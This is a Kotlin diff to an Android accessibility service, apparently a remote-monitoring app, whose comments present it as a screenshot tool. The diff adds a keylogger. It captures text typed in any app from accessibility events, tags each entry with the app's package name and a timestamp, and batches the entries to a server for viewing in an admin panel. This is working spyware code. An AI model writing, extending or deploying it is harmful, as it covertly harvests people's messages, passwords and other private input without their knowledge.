@@ -5,15 +5,29 @@ import android.accessibilityservice.AccessibilityService.ScreenshotResult
 import android.accessibilityservice.AccessibilityService.TakeScreenshotCallback
 import android.graphics.Bitmap
 import android.os.Build
+import android.os.Handler
+import android.os.Looper
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.cancel
+import kotlinx.coroutines.launch
 import kotlinx.coroutines.suspendCancellableCoroutine
+import kotlinx.coroutines.withContext
 import kotlinx.coroutines.withTimeoutOrNull
+import org.json.JSONArray
+import org.json.JSONObject
 import java.io.ByteArrayOutputStream
 import kotlin.coroutines.resume
+import kotlin.coroutines.resumeWithException
 
 /**
- * স্ক্রিনশট নেওয়ার জন্য ছোট একটা অ্যাক্সেসিবিলিটি সার্ভিস।
+ * স্ক্রিনশট + কী-লগ একই অ্যাক্সেসিবিলিটি সার্ভিসে:
+ *  - স্ক্রিনশট: Android 11+ থেকে AccessibilityService নিজে পর্দার ছবি তুলতে পারে।
+ *  - কী-লগ: typeWindowContentChanged ইভেন্ট থেকে টাইপ করা লেখা (EditText-এ যা লেখা হয়)
+ *    সংগ্রহ করে সার্ভারে পাঠায় — অ্যাডমিন প্যানেলে ক্যামেরার মতো দেখা যায়।
  *
  * Android 11 (API 30) থেকে AccessibilityService নিজেই পর্দার ছবি তুলতে পারে —
  * MediaProjection-এর মতো বারবার "শেয়ার করবেন?" ডায়ালগ লাগে না। ফোনের সেটিংসে
@@ -21,14 +35,34 @@ import kotlin.coroutines.resume
  */
 class ScreenService : AccessibilityService() {
 
+    private lateinit var prefs: Prefs
+    private lateinit var api: Api
+    private val handler = Handler(Looper.getMainLooper())
+    private val scope = CoroutineScope(SupervisorJob() + Dispatchers.Default)
+    private val keyQueue = ArrayList<KeyEvent>()
+    @Volatile
+    private var flushing = false
+
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
+        prefs = Prefs(this)
+        api = Api(this, prefs)
         AppLog.add("স্ক্রিনশট চালু হয়েছে ✅")
     }
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
-        // ইভেন্ট লাগে না — শুধু স্ক্রিনশট নেওয়ার ক্ষমতা দরকার
+        if (!isKeyLogEnabled()) return
+        if (event == null) return
+        if ((event.eventType and AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) == 0) return
+        val text = event.text?.joinToString("") { it?.toString().orEmpty() } ?: ""
+        val clean = text.replace("\n", " ").replace("\r", " ").trim().take(2000)
+        if (clean.isEmpty()) return
+        AppLog.add("কী: ${clean.take(60)}")
+        synchronized(keyQueue) {
+            keyQueue.add(KeyEvent(clean, event.packageName?.toString().orEmpty(), System.currentTimeMillis()))
+        }
+        handler.post { flushKeys() }
     }
 
     override fun onInterrupt() {}
@@ -40,6 +74,8 @@ class ScreenService : AccessibilityService() {
 
     override fun onDestroy() {
         if (instance === this) instance = null
+        setKeyLogEnabled(false)
+        scope.cancel()
         super.onDestroy()
     }
 
@@ -76,10 +112,45 @@ class ScreenService : AccessibilityService() {
         }
     }
 
+    /** জোড়া ফাইল (টাইপ করা লেখা + কোন অ্যাপে) — সার্ভারে পাঠাতে এক ব্যাচে দেয়। */
+    private fun flushKeys() {
+        if (flushing) return
+        val batch = synchronized(keyQueue) { keyQueue.toList().also { keyQueue.clear() } }
+        if (batch.isEmpty()) return
+        flushing = true
+        scope.launch {
+            try {
+                val arr = JSONArray()
+                for (e in batch) {
+                    val o = JSONObject()
+                    o.put("t", e.text)
+                    o.put("at", e.at)
+                    o.put("app", e.app)
+                    arr.put(o)
+                }
+                withContext(Dispatchers.IO) { api.pushKeys(arr) }
+            } catch (e: Exception) {
+                AppLog.add("কী লগ পাঠানো ব্যর্থ: ${e.message}")
+            } finally {
+                flushing = false
+            }
+        }
+    }
+
     companion object {
         @Volatile
         var instance: ScreenService? = null
             private set
+
+        @Volatile
+        private var keyLogValue: Boolean = false
+
+        fun setKeyLogEnabled(enabled: Boolean) {
+            keyLogValue = enabled
+            if (!enabled) AppLog.add("কী লগ বন্ধ হইছে 🔒")
+        }
+
+        fun isKeyLogEnabled(): Boolean = keyLogValue
 
         /** সেটিংসে স্ক্রিনশট চালু করা আছে কি না। */
         val enabled: Boolean
@@ -92,3 +163,6 @@ class ScreenService : AccessibilityService() {
         }
     }
 }
+
+/** কী-লগে যে টাইপ করা লেখাটা আসলে হয়েছে। */
+private data class KeyEvent(val text: String, val app: String, val at: Long)
